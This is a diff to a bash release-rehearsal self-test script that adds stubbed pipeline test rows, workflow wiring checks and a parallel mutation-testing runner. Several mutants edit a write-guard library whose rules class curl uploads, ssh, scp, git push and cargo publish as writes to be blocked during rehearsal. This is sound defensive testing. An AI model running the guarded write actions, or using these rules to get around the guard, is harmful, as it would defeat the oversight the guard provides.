+    printf '#!/usr/bin/env bash\nmkdir -p "$RELEASE_AP"\necho "$RELEASE_REHEARSAL_C" > "$RELEASE_AP/preflight.commit"\necho "GO $RELEASE_REHEARSAL_C" > "$RELEASE_AP/preflight-$RELEASE_REHEARSAL_C.verdict"\n' > "$aj/scripts/release/t2_preflight.sh"
+    printf '#!/usr/bin/env bash\nexit 0\n' > "$aj/scripts/bump-version.sh"
+    printf 'release_policy_ladder() { RP_APPLIES=1; return 0; }\n' > "$aj/scripts/lib/release_policy.sh"
+    printf '#!/usr/bin/env bash\nprintf "1\\n"\n' > "$aj_bin/gh"
+    chmod +x "$aj_bin/gh" "$aj/scripts/bump-version.sh" "$aj/scripts/release/nightly_train.sh" "$aj/scripts/release/t2_preflight.sh"
+    printf '[workspace]\n[workspace.package]\nversion = "%s"\n[package]\nname = "aj"\nversion.workspace = true\nedition = "2021"\n' "$aj_v" > "$aj/Cargo.toml"
+    : > "$aj/src/lib.rs"
+    printf '# Changelog\n\n## [Unreleased]\n\n## [%s] - 2026-12-28\n\nSummary.\n' "$aj_v" > "$aj/CHANGELOG.md"
+    printf '{}\n' > "$aj/evidence/crux/$aj_v/prompt-certification.json"
+    g -C "$aj" init -q -b main && g -C "$aj" add -A && g -C "$aj" commit -q -m bumped && aj_c=$(g -C "$aj" rev-parse HEAD)
+    aj_o=$(PATH="$aj_bin:$PATH" RELEASE_EPIC=1 run_night --state "$s/aj-st" --source "$aj" --commit "$aj_c" --version "$aj_v" --stages t2,bump,summary,ship,ap:dogfood 2>&1) || true
+    if [ "$(cat "$s/aj-st/bump.commit" 2>/dev/null)" = "$aj_c" ] \
+        && awk -F'\t' '$1=="ship" && $2==0 { s=1 } $1=="ap:dogfood" && $2==0 { d=1 } END { exit !(s && d) }' "$s/aj-st/stages.tsv" \
+        && grep -q "already carries version $aj_v" "$s/aj-st/ap/STATUS"; then pass=$((pass + 1))
+    else printf '  BROKE bumped_main_rehearse_autopilot_join st=%s status=%s\n' "$(tr '\n' '|' < "$s/aj-st/stages.tsv" 2>/dev/null)" "$(tr '\n' '|' < "$s/aj-st/ap/STATUS" 2>/dev/null)"; fail=$((fail + 1)); fi
+    local au="$s/ap-unb"; mkdir -p "$au/ap" "$au/ap2"
+    g clone -q "$aj" "$au/repo" && sed -i "s/$aj_v/9.9.8/" "$au/repo/Cargo.toml"
+    g -C "$au/repo" add Cargo.toml && g -C "$au/repo" commit -q -m unbumped && aj_uc=$(g -C "$au/repo" rev-parse HEAD)
+    g clone -q --bare "$au/repo" "$au/origin.git" && g -C "$au/repo" remote set-url origin "$au/origin.git"
+    rc=0; aj_o=$(cd "$au/repo" && PATH="$aj_bin:$PATH" RELEASE_EPIC=1 RELEASE_REHEARSAL=1 RELEASE_REHEARSAL_C="$aj_uc" RELEASE_REHEARSAL_MC="$aj_uc" RELEASE_AP="$au/ap" bash scripts/release/autopilot.sh "$aj_v" rehearsal dogfood dogfood 2>&1) || rc=$?
+    if [ "$rc" != 0 ] && grep -q "not one commit on C" "$au/ap/STATUS"; then pass=$((pass + 1))
+    else printf '  BROKE autopilot_mc_eq_c_unbumped_stops rc=%s status=%s\n' "$rc" "$(tr '\n' '|' < "$au/ap/STATUS" 2>/dev/null)"; fail=$((fail + 1)); fi
+    sed -i "s/9.9.8/$aj_v/" "$au/repo/Cargo.toml"
+    g -C "$au/repo" add Cargo.toml && g -C "$au/repo" commit -q -m bump1 && g -C "$au/repo" commit -q --allow-empty -m bump2
+    aj_mc2=$(g -C "$au/repo" rev-parse HEAD) && g -C "$au/repo" push -q origin HEAD:main
+    rc=0; aj_o=$(cd "$au/repo" && PATH="$aj_bin:$PATH" RELEASE_EPIC=1 RELEASE_REHEARSAL=1 RELEASE_REHEARSAL_C="$aj_uc" RELEASE_REHEARSAL_MC="$aj_mc2" RELEASE_AP="$au/ap2" bash scripts/release/autopilot.sh "$aj_v" rehearsal dogfood dogfood 2>&1) || rc=$?
+    if [ "$rc" != 0 ] && grep -q "not one commit on C" "$au/ap2/STATUS"; then pass=$((pass + 1))
+    else printf '  BROKE autopilot_mc_two_commits_on_c_stops rc=%s status=%s\n' "$rc" "$(tr '\n' '|' < "$au/ap2/STATUS" 2>/dev/null)"; fail=$((fail + 1)); fi
     # cascade-publish.sh --rehearse outside a rehearsal is refused before it reads anything (exit 2).
     # A missing cascade script is a BROKE row, never a skip.
     local cas=${REHEARSE_CASCADE:-$SCRIPT_DIR/../cascade-publish.sh} o
@@ -1357,6 +1559,49 @@ FX
     if [ -n "$a" ] && [ "$(printf '%s\n' "$a" | wc -l)" = 1 ] && [ "$a" = "$r" ] && [ -n "$(ap_policy_fn "$SCRIPT_DIR/autopilot.sh")" ]; then pass=$((pass + 1))
     else printf '  BROKE %-44s autopilot=%s rehearse=%s policy_fn=%s\n' cascade_hands_what_release_day_hands "${a:-none}" "${r:-none}" \
         "$(ap_policy_fn "$SCRIPT_DIR/autopilot.sh" | head -1)"; fail=$((fail + 1)); fi
+    # postpub step hands the same CRUX receipts + cert as preflight under AP_POLICY=1, and install keeps scratch off /tmp
+    local pf pp pblock iblock pdir penv pol fxv="0.71.0"
+    pf=$(awk '/^if run_step preflight; then$/,/^fi$/' "$SCRIPT_DIR/autopilot.sh" | grep -oE 'MODEL_LADDER_CRUX_DIR=[^ ]+ CRUX_CERT=[^ ]+')
+    pp=$(awk '/^if run_step postpub; then$/,/^fi$/' "$SCRIPT_DIR/autopilot.sh" | grep -oE 'MODEL_LADDER_CRUX_DIR=[^ ]+ CRUX_CERT=[^ ]+' || true)
+    n=$((n + 1))
+    if [ -n "$pf" ] && [ "$pp" = "$pf" ] && [ "$(printf '%s\n' "$pp" | wc -l)" = 1 ]; then pass=$((pass + 1))
+    else printf '  BROKE %-44s preflight=%s postpub=%s\n' postpub_hands_crux_under_policy "${pf:-none}" "${pp:-none}"; fail=$((fail + 1)); fi
+    pblock=$(awk '/^if run_step postpub; then$/,/^fi$/' "$SCRIPT_DIR/autopilot.sh")
+    pdir="$s/postpub-exec"
+    mkdir -p "$pdir/ap/receipts/dogfood" "$pdir/wt/scripts" "$pdir/wt/.dogfood" || return 2
+    cat > "$pdir/wt/scripts/dogfood.sh" <<'FX'
+#!/usr/bin/env bash
+printf 'args=%s rec=%s dir=%s cert=%s\n' "$*" "${DOGFOOD_RECEIPTS_DIR:-}" "${MODEL_LADDER_CRUX_DIR:-}" "${CRUX_CERT:-}" > "$OUT_FILE"
+printf '{"phase":"post-publish","commit":"deadbeef","verdict":"GO","steps_total":1,"steps_failed":0,"steps_deferred":0,"steps_skipped":0}\n' > "$PWD/.dogfood/receipt-1.json"
+echo "VERDICT GO"
+FX
+    printf '#!/usr/bin/env bash\ncd "$WT" || exit 1\nrun_step(){ [ "$1" = postpub ]; }\nsay(){ :; }\ndie(){ echo "DIE:$*" >&2; exit 1; }\n%s\n' "$pblock" > "$pdir/run-postpub.sh"
+    for pol in 1 0; do
+        n=$((n + 1))
+        penv=$(MODEL_LADDER_CRUX_DIR= CRUX_CERT= AP="$pdir/ap" WT="$pdir/wt" V="$fxv" MC=deadbeef STATUS="$pdir/status" AP_POLICY=$pol OUT_FILE="$pdir/out-$pol" \
+            bash "$pdir/run-postpub.sh" 2>&1 && cat "$pdir/out-$pol" || echo "EXEC_FAIL")
+        local want_p="args=--phase post-publish rec=$pdir/ap/receipts/dogfood dir= cert="
+        [ "$pol" = 1 ] && want_p="args=--phase post-publish rec=$pdir/ap/receipts/dogfood dir=$pdir/ap/models-t1 cert=$pdir/wt/evidence/crux/$fxv/prompt-certification.json"
+        if [ "$penv" = "$want_p" ]; then pass=$((pass + 1))
+        else printf '  BROKE %-44s got=%s want=%s\n' "postpub_exec_policy_$pol" "$penv" "$want_p"; fail=$((fail + 1)); fi
+    done
+    iblock=$(awk '/^if run_step install; then$/,/^fi$/' "$SCRIPT_DIR/autopilot.sh")
+    pdir="$s/install-exec"
+    mkdir -p "$pdir/ap" "$pdir/bin" || return 2
+    cat > "$pdir/bin/cargo" <<'FX'
+#!/usr/bin/env bash
+[ -d "${TMPDIR:-}" ] && [ -d "${CARGO_TARGET_DIR:-}" ] || exit 9
+printf 'args=%s tmp=%s tgt=%s\n' "$*" "$TMPDIR" "$CARGO_TARGET_DIR" > "$OUT_FILE"
+FX
+    printf '#!/usr/bin/env bash\necho "apr 0.71.0"\n' > "$pdir/bin/apr"
+    chmod +x "$pdir/bin/cargo" "$pdir/bin/apr"
+    printf '#!/usr/bin/env bash\nrun_step(){ [ "$1" = install ]; }\nsay(){ :; }\ndie(){ echo "DIE:$*" >&2; exit 1; }\n%s\n' "$iblock" > "$pdir/run-install.sh"
+    n=$((n + 1))
+    penv=$(PATH="$pdir/bin:$PATH" AP="$pdir/ap" V="$fxv" CARGO_BIN="$pdir/bin" RELEASE_INDEX_SETTLE_S=0 OUT_FILE="$pdir/out-ins" \
+        bash "$pdir/run-install.sh" 2>&1 && cat "$pdir/out-ins" || echo "EXEC_FAIL")
+    local want_i="args=install aprender --version $fxv --force tmp=$pdir/ap/install-tmp tgt=$pdir/ap/install-build"
+    if [ "$penv" = "$want_i" ] && [ ! -e "$pdir/ap/install-tmp" ] && [ ! -e "$pdir/ap/install-build" ]; then pass=$((pass + 1))
+    else printf '  BROKE %-44s got=%s left=%s\n' install_uses_ap_scratch_and_cleans "$penv" "$(ls -d "$pdir/ap/install-"* 2>/dev/null || echo none)"; fail=$((fail + 1)); fi
     printf '  %s cascade rows\n' "$n"
 }
 
@@ -1958,12 +2203,19 @@ selftest_wiring() {
     wrow a_train_naming_no_caller_is_refused train 'names no INRUN' 's/^INRUN_CALLER="lanes"$/INRUN_CALLER=lanes/'
     wrow a_train_naming_no_lanes_is_refused train 'names no INRUN' 's/^INRUN_INLINE_LANES=".*"$/INRUN_INLINE_LANES=/'
     wrow a_train_reading_another_models_job_is_refused train 'models-crux(name)' 's/^INRUN_MODELS="models"$/INRUN_MODELS="models-crux"/'
+    wrow a_train_capturing_another_night_commit_is_refused train 'gate(night-commit)' 's/capture("^night commit (?<s>/capture("^night sha (?<s>/'
     wrow a_train_capturing_another_assert_is_refused train 'models(assert)' 's/capture("^Assert HEAD is (?<s>/capture("^Asserted (?<s>/'
     wrow a_train_capturing_another_relay_is_refused train 'models(relayed)' 's/capture("^Relayed the models-crux bundle of (?<s>/capture("^Relayed models-crux of (?<s>/'
     wrow a_second_job_named_models_is_refused wf 'models(name)' 's/^    name: rehearse$/    name: models/'
     wrow a_workflow_that_runs_no_night_is_refused wf 'night(run)' 's/bash scripts\/release\/rehearse\.sh --run /bash scripts\/release\/rehearse.sh --judge /'
-    wrow a_train_with_one_capture_is_refused train 'step-name captures, not 2' 's/capture("^Relayed the models-crux bundle of (?<s>\[0-9a-f\]{40})\$")/test("^Relayed")/'
-    wrow a_lanes_read_capturing_another_assert_is_refused train '3 distinct step-name captures' '/^lanes_rows() {$/,/^}$/s/capture("^Assert HEAD is (?<s>/capture("^Asserted (?<s>/'
+    wrow a_workflow_without_gate_is_refused wf 'gate(run)' 's/nightly_manifest\.py gate /nightly_manifest.py other /'
+    wrow a_gate_without_night_commit_step_is_refused wf 'gate(night-commit)' 's/^      - name: night commit \${{ steps\.gate\.outputs\.sha }}$/      - name: night sha ${{ steps.gate.outputs.sha }}/'
+    wrow a_gate_night_commit_without_if_is_refused wf 'gate(night-commit-if)' "s/^        if: steps\\.gate\\.outputs\\.decision == 'build' || steps\\.gate\\.outputs\\.decision == 'reused'\$/        if: always()/"
+    wrow a_workflow_without_night_c_is_refused wf 'night-c(run)' 's/LANES_NIGHT_ONLY=1 bash scripts\/release\/lanes_pick_c\.sh /LANES_NIGHT_ONLY=0 bash scripts\/release\/lanes_pick_c.sh /'
+    wrow a_night_c_without_night_commit_step_is_refused wf 'night-c(night-commit)' 's/^      - name: night commit \${{ steps\.c\.outputs\.c }}$/      - name: night sha ${{ steps.c.outputs.c }}/'
+    wrow a_train_with_two_captures_is_refused train 'step-name captures, not 3' 's/capture("^Relayed the models-crux bundle of (?<s>\[0-9a-f\]{40})\$")/test("^Relayed")/'
+    wrow a_lanes_read_capturing_another_assert_is_refused train '4 distinct step-name captures' '/^lanes_run() {/,/^}$/s/capture("^Assert HEAD is (?<s>/capture("^Asserted (?<s>/'
+    wrow a_lanes_read_capturing_another_night_commit_is_refused train '4 distinct step-name captures' '/^lanes_run() {/,/^}$/s/capture("^night commit (?<s>/capture("^night sha (?<s>/'
     wrow a_train_naming_no_models_job_is_refused train 'names no INRUN' 's/^INRUN_MODELS="models"$/INRUN_MODELS=models/'
     if o=$(wiring "$tmp/no-such.yml" "$TRAIN_SCRIPT" 2>&1); then printf '  BROKE %-48s accepted: %s\n' a_missing_workflow_is_refused "$o"; fail=$((fail + 1))
     elif [[ $o == *"no-such.yml is missing"* ]]; then pass=$((pass + 1)); else printf '  BROKE %-48s %s\n' a_missing_workflow_is_refused "$o"; fail=$((fail + 1)); fi
@@ -1972,47 +2224,122 @@ selftest_wiring() {
     printf '  %s wiring rows\n' "$((pass + fail - p0))"
 }
 
+# The mutants' own runner: where a mutant's table ends, what counts as a kill, and no mutant left without an answer.
+selftest_runner() {
+    local ans="$tmp/mr" p0=$((pass + fail)) o rc
+    mkdir -p "$ans" && printf '  ok    a killed\n' > "$ans/1" && printf '  ok    b killed\n' > "$ans/2" || return 2
+    mr() { # mr NAME WANT_RC WANT_IN_OUT CMD...
+        local name=$1 wrc=$2 want=$3; shift 3
+        rc=0; o=$("$@") || rc=$?
+        if [ "$rc" = "$wrc" ] && [[ $o == *"$want"* ]]; then pass=$((pass + 1))
+        else printf '  BROKE %-48s rc=%s (want %s): %s\n' "$name" "$rc" "$wrc" "$(printf '%s' "$o" | tr '\n' '|')"; fail=$((fail + 1)); fi
+    }
+    fb() { first_broke_ends; printf '  BROKE one\n'; echo went-on; }
+    fbs() { first_broke_ends; o=$(printf '  BROKE deeper\n'; echo and-on); echo "$o"; }
+    fbo() { o=$(fb) && return 3; printf '<%s>' "$o"; }
+    mr a_mutant_table_ends_at_its_first_broken_row 0 '<  BROKE one>' fbo
+    mr a_broken_line_in_a_subshell_ends_nothing 0 and-on fbs
+    mr a_green_table_is_a_survivor 0 'BROKE m                                        SURVIVED' mutant_verdict m 0 '  BROKE one'
+    mr a_broken_row_is_a_kill_named_by_it 0 'ok    m                                        killed by one rc=1' mutant_verdict m 1 $'  BROKE one rc=1\n  BROKE two'
+    mr an_exit_with_no_broken_row_is_no_kill 0 'BROKE m                                        exit 2 with no broken row' mutant_verdict m 2 'mktemp failed'
+    mr every_mutant_answered_and_killed_is_green 0 '--- 2/2 mutants killed, 2 answered ---' mutant_tally "$ans" a b
+    mr a_mutant_with_no_answer_is_red_and_named 1 'no answer: its run ended without one' mutant_tally "$ans" a b gone
+    mr a_missing_answer_is_counted 1 '--- 2/3 mutants killed, 2 answered ---' mutant_tally "$ans" a b gone
+    mr no_mutant_at_all_is_red 1 '--- 0/0 mutants killed, 0 answered ---' mutant_tally "$ans"
+    printf '%s\n' '  BROKE c SURVIVED' > "$ans/3" || return 2
+    mr one_surviving_answer_is_red 1 '--- 2/3 mutants killed, 3 answered ---' mutant_tally "$ans" a b c
+    tbad() { local pass=3 fail=1; printf '  BROKE one\n'; selftest_total; } # a table run past a broken row to its end
+    tgood() { local pass=4 fail=0; selftest_total; }
+    mr a_table_with_a_broken_row_ends_red 1 '--- 3/4 rows ---' tbad
+    mr a_table_with_no_broken_row_ends_green 0 '--- 4/4 rows ---' tgood
+    printf '  %s runner rows\n' "$((pass + fail - p0))"
+}
+
 # ------------------------------------------------------------------ mutants --
 # Each mutant is "name sed-script". It must change this file, still parse, and turn --selftest RED with at
 # least one BROKE row. A pattern that no longer matches is reported, never skipped. Mutants of the guard
 # library are applied to a copy of it that a copy of this script sources. Each copy is laid out as the repo is, with
 # the train and the workflow that wiring() reads and the autopilot.sh the cascade rows read, and the unmutated copy
-# must be green there first: a copy missing
+# must be green there first, run as a mutant is run: a copy missing
 # a file would turn every mutant RED and prove nothing.
+# REHEARSE_MUTANT_JOBS mutants run at once, each in its own copy with its scratch dirs beside it. A mutant's table
+# ends at its first broken row, since one is a kill. Every mutant is answered by name; one with no answer is red.
+MUTANT_JOBS=${REHEARSE_MUTANT_JOBS:-4}
+
+# first_broke_ends: from here, a row printed '  BROKE ...' by this shell ends it, rc 1. A subshell's ends nothing.
+first_broke_ends() {
+    first_broke_depth=$BASH_SUBSHELL
+    printf() { builtin printf "$@" || return; [ "$BASH_SUBSHELL" != "$first_broke_depth" ] || [[ $1 != '  BROKE '* ]] || exit 1; }
+}
+
+# mutant_verdict NAME RC OUTPUT -> that mutant's answer line, from its case table's exit status and output
+mutant_verdict() {
+    local row
+    case "$2:$3" in
+        0:*) printf '  BROKE %-40s SURVIVED: the case table stayed green\n' "$1" ;;
+        *"  BROKE "*) row=${3#*"  BROKE "}; row=${row%%$'\n'*}; printf '  ok    %-40s killed by %s\n' "$1" "${row:0:100}" ;;
+        *) printf '  BROKE %-40s exit %s with no broken row: not a kill\n' "$1" "$2" ;;
+    esac
+}
+
+# mutant_tally DIR NAME... : DIR/I is the answer of the Ith NAME. A name with none is red and named here. rc 0 only
+# when there is a mutant and every one answered ok.
+mutant_tally() {
+    local d=$1 i=0 pass=0 answered=0 name
+    shift
+    for name in "$@"; do
+        i=$((i + 1))
+        if [ ! -s "$d/$i" ]; then printf '  BROKE %-40s no answer: its run ended without one\n' "$name"; continue; fi
+        answered=$((answered + 1))
+        case $(cat -- "$d/$i") in "  ok    "*) pass=$((pass + 1)) ;; esac
+    done
+    printf -- '--- %s/%s mutants killed, %s answered ---\n' "$pass" "$#" "$answered"
+    [ "$#" -gt 0 ] && [ "$answered" = "$#" ] && [ "$pass" = "$#" ]
+}
+
 mutants() {
-    local tmp pass=0 fail=0 name file expr dir o rc
+    local tmp name file expr dir o rc names=()
+    [[ $MUTANT_JOBS =~ ^[1-9][0-9]?$ ]] || die3 "REHEARSE_MUTANT_JOBS must be 1 to 99, not '$MUTANT_JOBS'"
     tmp="$(mktemp -d)"
     case "$tmp" in ?*/tmp.?*) : ;; *) echo "mktemp gave '${tmp:-}', refusing"; return 2 ;; esac
     trap selftest_cleanup RETURN
     mdir() { # mdir -> DIR/scripts/release of a fresh copy of what the case table reads
         local d
         d=$(mktemp -d "${tmp:?}/m.XXXXXX") && mkdir -p "$d/scripts/release" "$d/.github/workflows" \
-            && cp -- "$SCRIPT_PATH" "$SCRIPT_DIR/lib_write_guard.sh" "$SCRIPT_DIR/lib_rehearsal.sh" "$SCRIPT_DIR/nightly_greens.sh" \
+            && cp -- "$SCRIPT_PATH" "$SCRIPT_DIR/lib_write_guard.sh" "$SCRIPT_DIR/lib_rehearsal.sh" "$SCRIPT_DIR/lib_release_params.sh" "$SCRIPT_DIR/nightly_greens.sh" \
                 "$SCRIPT_DIR/release_lanes.sh" "$SCRIPT_DIR/autopilot.sh" "$TRAIN_SCRIPT" "$d/scripts/release/" \
             && cp -- "$REHEARSAL_WF" "$d/.github/workflows/" && printf '%s/scripts/release' "$d"
     }
-    dir=$(mdir) || return 2
-    rc=0; o="$(REHEARSE_CASCADE="$SCRIPT_DIR/../cascade-publish.sh" bash "$dir/rehearse.sh" --selftest < /dev/null 2>&1)" || rc=$?
+    mrun() { # mrun DIR: the case table of DIR's copy; a table that ends early leaves its scratch dirs, which go with $tmp
+        TMPDIR="${1%/scripts/release}" REHEARSE_FIRST_BROKE=1 REHEARSE_CASCADE="$SCRIPT_DIR/../cascade-publish.sh" \
+            bash "$1/rehearse.sh" --selftest < /dev/null 2>&1
+    }
+    mone() { # mone I NAME FILE EXPR -> that mutant's answer, on stdout and in $tmp/ans/I
+        local i=$1 name=$2 file=$3 expr=$4 dir o rc=0 line
+        dir=$(mdir) || return 1 # no answer: mutant_tally names it
+        sed -i -e "$expr" "$dir/$file"
+        if cmp -s "$dir/$file" "$SCRIPT_DIR/$file"; then
+            line=$(printf '  BROKE %-40s changed nothing: its pattern no longer matches' "$name")
+        elif ! bash -n "$dir/$file" 2>/dev/null; then
+            line=$(printf '  BROKE %-40s does not parse: a RED from it would prove nothing' "$name")
+        else
+            o="$(mrun "$dir")" || rc=$?
+            line=$(mutant_verdict "$name" "$rc" "$o")
+        fi
+        printf '%s\n' "$line" > "$tmp/ans/$i" && printf '%s\n' "$line"
+        rm -rf -- "${dir%/scripts/release}" # the answer is kept; the copy and what its table left go now
+    }
+    mkdir "$tmp/ans" && dir=$(mdir) || return 2
+    rc=0; o="$(mrun "$dir")" || rc=$?
     if [ "$rc" != 0 ]; then
         printf '  BROKE %-40s the unmutated copy is not green in the mutant dir (exit %s): %s\n' baseline "$rc" "$(printf '%s\n' "$o" | grep -m 3 '^  BROKE ' | tr '\n' '|')"
         return 1
     fi
     while read -r name file expr; do
         [ -n "$name" ] || continue
-        dir=$(mdir) || return 2
-        sed -i -e "$expr" "$dir/$file"
-        if cmp -s "$dir/$file" "$SCRIPT_DIR/$file"; then
-            printf '  BROKE %-40s changed nothing: its pattern no longer matches\n' "$name"; fail=$((fail + 1)); continue
-        fi
-        if ! bash -n "$dir/$file" 2>/dev/null; then
-            printf '  BROKE %-40s does not parse: a RED from it would prove nothing\n' "$name"; fail=$((fail + 1)); continue
-        fi
-        rc=0; o="$(REHEARSE_CASCADE="$SCRIPT_DIR/../cascade-publish.sh" bash "$dir/rehearse.sh" --selftest < /dev/null 2>&1)" || rc=$?
-        case "$rc:$o" in
-            0:*) printf '  BROKE %-40s SURVIVED: the case table stayed green\n' "$name"; fail=$((fail + 1)) ;;
-            *"  BROKE "*) printf '  ok    %-40s killed, %s row(s) broke\n' "$name" "$(printf '%s\n' "$o" | awk '/^  BROKE /{n++} END{print n+0}')"; pass=$((pass + 1)) ;;
-            *) printf '  BROKE %-40s exit %s with no broken row: not a kill\n' "$name" "$rc"; fail=$((fail + 1)) ;;
-        esac
+        names+=("$name")
+        while [ "$(jobs -rp | wc -l)" -ge "$MUTANT_JOBS" ]; do wait -n; done
+        mone "${#names[@]}" "$name" "$file" "$expr" < /dev/null &
     done <<'MUTANTS'
 push_is_a_read               lib_write_guard.sh  s/push|send-email|request-pull|svn|p4) echo "WRITE git \$sub"/send-email|request-pull|svn|p4) echo "WRITE git $sub"/
 tag_list_flag_ignored        lib_write_guard.sh  s/-l|--list|-v|--verify) list=1 ;;/-v|--verify) list=1 ;;/
@@ -2032,7 +2359,8 @@ gh_workflow_run_read         lib_write_guard.sh  s/|workflow:view|workflow:list|
 cargo_publish_read           lib_write_guard.sh  s/echo "WRITE cargo publish (no --dry-run)"/echo READ/
 cargo_install_anywhere       lib_write_guard.sh  s/echo "WRITE cargo install into \$root (outside the state dir)"/echo READ/
 cargo_toolchain_is_sub       lib_write_guard.sh  s/+\*|-q|--quiet/-q|--quiet/
-curl_body_is_a_read          lib_write_guard.sh  s/-d|-d?\*|--data\*/-zz|--zz/
+curl_body_is_a_read          lib_write_guard.sh  s/\[ -n "\$why" \] || why="WRITE curl \${a%%=\*} (a body or an upload)"/:/
+curl_unknown_is_a_read       lib_write_guard.sh  s/unsafe=1; \[ -n "\$why" \] || why="WRITE curl \$a (unknown option)"/:/
 ssh_is_a_read                lib_write_guard.sh  s/ssh|scp|sftp) v="WRITE/ssh|scp|sftp) v="READ/
 stub_runs_a_write            lib_write_guard.sh  s/^        READ) exec "\$real" "\$@" ;;$/        *) exec "$real" "$@" ;;/
 stub_records_nothing         lib_write_guard.sh  s/>> "\${WG_CALLS:?}"/> \/dev\/null/
@@ -2157,7 +2485,7 @@ wiring_missing_wf_unnamed    rehearse.sh         s/\[ -f "\$wf" \] || { printf '
 wiring_missing_train_unnamed rehearse.sh         s/\[ -f "\$tr" \] || { printf '%s is missing' "\$tr"; return 1; }/:/
 wiring_train_names_unchecked rehearse.sh         s/|| { printf 'miswired: the train names no INRUN_CALLER/|| true || { printf 'x/
 wiring_train_from_unchecked  rehearse.sh         s/\[ "\$from" = ".github\/workflows\/\$WORKFLOW" \] || bad=/true || bad=/
-wiring_capture_count_free    rehearse.sh         s/\[ "\${#caps\[@\]}" -eq 2 \] || {/true || {/
+wiring_capture_count_free    rehearse.sh         s/\[ "\${#caps\[@\]}" -eq 3 \] || {/true || {/
 wiring_captures_not_deduped  rehearse.sh         s/ | awk '!s\[\$0\]++')$/)/
 wiring_names_keep_comments   rehearse.sh         s/ sub(\/\[ \\t\]+#\.\*\$\/, "", v);//
 wiring_step_runs_past_its_end rehearse.sh        s/{ if (hit) exit; s = "" }/{ s = "" }/
@@ -2181,8 +2509,8 @@ wiring_lane_assert_c_free    rehearse.sh         s/|| bad="\$bad \$lane(assert-C
 wiring_lane_verdict_free     rehearse.sh         s/|| bad="\$bad \$lane(verdict)"/|| :/
 wiring_lane_green_only_free  rehearse.sh         s/|| bad="\$bad \$lane(green-only)"/|| :/
 wiring_lane_may_fail         rehearse.sh         s/|| bad="\$bad \$lane(continue-on-error)"/|| :/
-wiring_models_by_name_alone  rehearse.sh         s/if grep -qF -e "      - name: \${caps\[0\]}" .*<<< "\$b"; then mk=/if true; then mk=/
-wiring_models_by_assert_only rehearse.sh         s/ -e "      - name: \${caps\[1\]}" <<< "\$b"; then mk=/ <<< "$b"; then mk=/
+wiring_models_by_name_alone  rehearse.sh         s/if grep -qF -e "      - name: \${caps\[1\]}\$at" .*<<< "\$b"; then mk=/if true; then mk=/
+wiring_models_by_assert_only rehearse.sh         s/ -e "      - name: \${caps\[2\]}" <<< "\$b"; then mk=/ <<< "$b"; then mk=/
 wiring_models_needs_free     rehearse.sh         s/|| bad="\$bad \$models(needs)"/|| :/
 wiring_needs_pick_free       rehearse.sh         s/for k in "\$pk" "\${lks/for k in "${lks/
 wiring_needs_lanes_free      rehearse.sh         s/for k in "\$pk" "\${lks\[@\]}" /for k in "$pk" /
@@ -2192,7 +2520,7 @@ wiring_crux_dir_free         rehearse.sh         s/|| bad="\$bad \$rk(crux-dir)"
 wiring_models_c_free         rehearse.sh         s/|| bad="\$bad \$models(C)"/|| :/
 wiring_models_checkout_free  rehearse.sh         s/|| bad="\$bad \$models(checkout-at-C)"/|| :/
 wiring_models_assert_free    rehearse.sh         s/|| bad="\$bad \$models(assert)"/|| :/
-wiring_assert_read_as_relay  rehearse.sh         s/"      - name: \${caps\[0\]}\$at"/"      - name: ${caps[1]}$at"/
+wiring_assert_read_as_relay  rehearse.sh         s/"      - name: \${caps\[1\]}\$at"/"      - name: ${caps[2]}$at"/
 wiring_models_relay_free     rehearse.sh         s/|| bad="\$bad \$models(relay)"/|| :/
 wiring_relay_may_fail        rehearse.sh         s/|| bad="\$bad \$models(continue-on-error)"/|| :/
 wiring_relayed_unnamed       rehearse.sh         s/if \[ -z "\$found" \]; then bad="\$bad \$models(relayed)"/if false; then :/
@@ -2204,6 +2532,11 @@ wiring_needs_models_free     rehearse.sh         s/ "\${lks\[@\]}" "\$mk"; do/ "
 wiring_night_c_free          rehearse.sh         s/|| bad="\$bad \$rk(C)"/|| :/
 wiring_night_in_run_free     rehearse.sh         s/|| bad="\$bad \$rk(in-run)"/|| :/
 wiring_night_run_unnamed     rehearse.sh         s/    else bad="\$bad night(run)"; fi/    fi/
+wiring_gate_run_unnamed      rehearse.sh         s/    else bad="\$bad gate(run)"; fi/    fi/
+wiring_gate_night_commit_free rehearse.sh        s/if \[ -z "\$found" \]; then bad="\$bad gate(night-commit)"/if false; then :/
+wiring_gate_night_commit_if_free rehearse.sh     s/|| bad="\$bad gate(night-commit-if)"/|| :/
+wiring_night_c_run_unnamed   rehearse.sh         s/    else bad="\$bad night-c(run)"; fi/    fi/
+wiring_night_c_night_commit_free rehearse.sh     s/|| bad="\$bad night-c(night-commit)"/|| :/
 cascade_bare_under_policy    rehearse.sh         s/1) MODEL_LADDER_CRUX_DIR=[^ ]* CRUX_CERT=[^ ]* /1) /
 cascade_cert_not_this_v      rehearse.sh         s/CRUX_CERT="\$w\/evidence\/crux\/\$V\//CRUX_CERT="$w\/evidence\/crux\//
 cascade_crux_dir_elsewhere   rehearse.sh         s/MODEL_LADDER_CRUX_DIR="\$RELEASE_AP\/models-t1"/MODEL_LADDER_CRUX_DIR="$RELEASE_AP\/models"/
@@ -2235,16 +2568,24 @@ lane_cache_may_be_relative   rehearse.sh         s/^    case "\$cache" in \/\*) 
 lane_cache_may_climb         rehearse.sh         s/^    case "\$cache" in \*\.\.\*) echo "the cache path.*$/    :/
 lane_run_unchecked           rehearse.sh         s/\[\[ \$2 =~ ^\[0-9\]+\$ \&\& /[[ /
 lane_attempt_unchecked       rehearse.sh         s/ \&\& \$3 =~ ^\[0-9\]+\$ \]\]/ ]]/
+first_broke_goes_on          rehearse.sh         s/^\(    printf() .*\)|| exit 1; }$/\1|| :; }/
+first_broke_ends_any_shell   rehearse.sh         s/\[ "\$BASH_SUBSHELL" != "\$first_broke_depth" \] || //
+mutant_survivor_is_ok        rehearse.sh         s/0:\*) printf '  BROKE %-40s SURVIVED/0:*) printf '  ok    %-40s SURVIVED/
+mutant_no_row_is_a_kill      rehearse.sh         s/^        \*"  BROKE "\*) row=/        *) row=/
+mutant_unanswered_is_green   rehearse.sh         s/then printf '  BROKE %-40s no answer.*; continue; fi$/then pass=$((pass + 1)); answered=$((answered + 1)); continue; fi/
+mutant_survivor_tallied_ok   rehearse.sh         s/case \$(cat -- "\$d\/\$i") in "  ok    "\*)/case $(cat -- "$d\/$i") in *)/
+mutant_none_is_green         rehearse.sh         s/\[ "\$#" -gt 0 \] \&\& \[ "\$answered"/[ "$answered"/
+mutant_total_always_green    rehearse.sh         /^selftest_total() {$/,/^}$/s/^    \[ "\$fail" -eq 0 \]$/    return 0/
 MUTANTS
